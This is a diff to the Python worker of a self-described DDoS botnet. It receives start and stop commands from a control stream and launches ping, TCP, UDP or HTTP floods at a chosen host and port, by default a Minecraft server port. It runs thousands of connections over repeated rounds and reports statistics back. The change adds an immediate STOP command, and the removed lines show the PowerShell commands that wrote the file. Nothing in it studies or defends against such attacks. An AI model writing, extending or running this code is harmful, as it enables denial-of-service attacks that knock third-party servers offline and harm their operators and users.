@@ -1,7 +1,6 @@
-cd D:\24\ddos\github
-@'
-# main.py — 24san botnet ワーカー（ping/tcp/udp/http + 連続ラウンド + pin保持）
+# main.py — TeamACE botnet ワーカー（ping/tcp/udp/http + 連続ラウンド + pin保持 + STOP即停止）
 #   payload: {"start":..,"duration":600,"repeat":10,"gap":0,"mode":"ping","host":..,"ip":..,"port":25565,"bytes":1400,"conns":1536,"timeout":1.2,"pin":32}
+#   STOP:    {"stop":true}  → 走っている接続タスクを cancel して即 ready に戻る
 
 import asyncio
 import json
@@ -42,6 +41,7 @@ def _fork_name():
 FORK = _fork_name()
 commands = queue.Queue()
 LAST_STATS = {"stats": None, "cfg": None, "hb": 0.0}
+STOP_STATE = {"version": 0, "at": 0.0, "id": None}
 
 
 def log(msg):
@@ -414,19 +414,28 @@ async def strike(start, duration, cfg=None):
     total = max(2.0, float(duration))
     per = total / rounds
 
+    stats = new_stats()
+    stats["pin"] = pin
+    stop_v0 = STOP_STATE["version"]
+
     delay = start - time.time()
     if delay > 0:
         log("合図: 開始まで %.1f 秒待機 (mode=%s %s:%d conns=%d tmo=%.1fs pin=%d %ds×%d)" % (
             delay, cfg["mode"], cfg["host"], cfg["port"], conns, tmo, pin, total, rounds))
-        await asyncio.sleep(delay)
+        while time.time() < start and STOP_STATE["version"] == stop_v0:
+            await asyncio.sleep(min(0.25, max(0.05, start - time.time())))
+        if STOP_STATE["version"] != stop_v0:
+            log("■ STOP: 開始待ちの間に停止合図 → 発射しません")
+            await asyncio.to_thread(publish_stats, "final", 0.0, stats, cfg, True)
+            await asyncio.to_thread(publish_stats, "ready", 0.0, stats, cfg, False, 1)
+            return
     else:
         log("合図: %.1f 秒遅れ → 即開始" % (-delay))
         start = time.time()
+
     ip = resolve_ip(cfg["host"], cfg["ip"])
     blobs = make_blobs(cfg)
 
-    stats = new_stats()
-    stats["pin"] = pin
     probe = new_stats()
     for _ in range(3):
         try:
@@ -444,9 +453,11 @@ async def strike(start, duration, cfg=None):
     await asyncio.to_thread(publish_stats, "strike", 0.0, stats, cfg)
     last_pub = t0
     last_at, last_sent = t0, 0
+    stopped_early = False
 
     for r in range(rounds):
-        if time.time() >= end_all:
+        if time.time() >= end_all or STOP_STATE["version"] != stop_v0:
+            stopped_early = STOP_STATE["version"] != stop_v0
             break
         r_deadline = min(end_all, time.time() + per)
         if cfg["mode"] == "udp":
@@ -456,7 +467,11 @@ async def strike(start, duration, cfg=None):
             if pin > 0:
                 tasks += [asyncio.create_task(pin_worker(r_deadline, ip, cfg, blobs, stats, tmo)) for _ in range(pin)]
         while time.time() < r_deadline:
-            await asyncio.sleep(min(1.0, max(0.05, r_deadline - time.time())))
+            if STOP_STATE["version"] != stop_v0:
+                stopped_early = True
+                log("■ STOP: ラウンド %d/%d を中断 (%s)" % (r + 1, rounds, FORK))
+                break
+            await asyncio.sleep(min(0.25, max(0.05, r_deadline - time.time())))
             now = time.time()
             if now - last_at >= 5 or now >= r_deadline:
                 dt = max(0.001, now - last_at)
@@ -470,19 +485,30 @@ async def strike(start, duration, cfg=None):
             if now - last_pub >= STATS_EVERY:
                 last_pub = now
                 await asyncio.to_thread(publish_stats, "strike", now - t0, stats, cfg)
+        if stopped_early:
+            for t in tasks:
+                t.cancel()
+            try:
+                await asyncio.gather(*tasks, return_exceptions=True)
+            except BaseException:
+                pass
+            break
         await asyncio.gather(*tasks, return_exceptions=True)
         if r + 1 < rounds and gap > 0 and time.time() + gap < end_all:
             await asyncio.sleep(gap)
 
     el = max(0.001, time.time() - t0)
+    if stopped_early:
+        log("■ STOP で中断: 予定 %.0f 秒 → 実 %.0f 秒" % (total, el))
     log("=== 終了: %.0f 秒 / 送信 %d (%.0f/s) / 接続 %d / 成功 %d / 失敗 %d / %.1fMB ===" % (
         el, stats["sent"], stats["sent"] / el, stats["connected"], stats["ok"], stats["err"],
         stats["bytes"] / 1048576.0))
     if stats["kinds"]:
         log("エラー内訳: " + kinds_str(stats, 8))
-    summary("- [%s] mode=%s %s:%d conns=%d tmo=%.1f %d×%.0fs 送信 %d / 接続 %d / 成功 %d / 失敗 %d" % (
+    summary("- [%s] mode=%s %s:%d conns=%d tmo=%.1f %d×%.0fs 送信 %d / 接続 %d / 成功 %d / 失敗 %d%s" % (
         FORK, cfg["mode"], cfg["host"], cfg["port"], conns, tmo, rounds, per,
-        stats["sent"], stats["connected"], stats["ok"], stats["err"]))
+        stats["sent"], stats["connected"], stats["ok"], stats["err"],
+        " (STOP中断)" if stopped_early else ""))
     LAST_STATS["stats"] = stats
     LAST_STATS["cfg"] = cfg
     await asyncio.to_thread(publish_stats, "final", el, stats, cfg, True)
@@ -507,6 +533,15 @@ def watch_control():
                     if m.get("event") != "message":
                         continue
                     since = max(since, int(m.get("time", since)))
+                    try:
+                        _c = json.loads(m.get("message", ""))
+                    except Exception:
+                        _c = None
+                    if isinstance(_c, dict) and (_c.get("stop") or str(_c.get("cmd", "")).lower() == "stop"):
+                        STOP_STATE["version"] += 1
+                        STOP_STATE["at"] = time.time()
+                        STOP_STATE["id"] = m.get("id")
+                        log("■ STOP 合図を受信 (#%d) → 攻撃を即中断します" % STOP_STATE["version"])
                     commands.put(m)
         except Exception as e:
             log("制御ストリームが切れました: %s → 2 秒後に再接続" % e)
@@ -528,15 +563,20 @@ async def listen_loop(end_ts, seen):
                 seen.add(mid)
                 try:
                     cmd = json.loads(m.get("message", ""))
-                    start = float(cmd["start"])
-                    duration = float(cmd.get("duration", 60))
+                    if isinstance(cmd, dict) and (cmd.get("stop") or str(cmd.get("cmd", "")).lower() == "stop"):
+                        cmd = None
+                    elif isinstance(cmd, dict) and "start" in cmd:
+                        start_t = float(cmd["start"])
+                        dur_t = float(cmd.get("duration", 60))
+                    else:
+                        cmd = None
                 except Exception:
                     cmd = None
                 if cmd is not None:
-                    if start + duration < time.time() - 2:
+                    if start_t + dur_t < time.time() - 2:
                         log("古い合図なのでスキップ")
                     else:
-                        await strike(start, duration, cmd)
+                        await strike(start_t, dur_t, cmd)
                         last_hb = time.time()
         if time.time() - last_hb >= 60:
             last_hb = time.time()
@@ -567,7 +607,7 @@ async def gha_main():
                 await asyncio.to_thread(publish_stats, "ready", 0.0, LAST_STATS.get("stats") or new_stats(), cfg)
         await strike(start, duration, cfg)
     else:
-        log("最初の一斉攻撃はなし（待機のみ。go.py の y / a で発射）")
+        log("最初の一斉攻撃はなし（待機のみ。go.py の y / f / a / b で発射）")
 
     if time.time() < end_ts:
         log("待機中: 親PCからの合図を待ちます（残り %.0f 分）" % ((end_ts - time.time()) / 60.0))
@@ -593,5 +633,3 @@ async def main():
 
 if __name__ == "__main__":
     asyncio.run(main())
-'@ | Set-Content -Encoding utf8 main.py
-py -c "import ast;ast.parse(open('main.py',encoding='utf-8').read());print('構文OK main.py')"
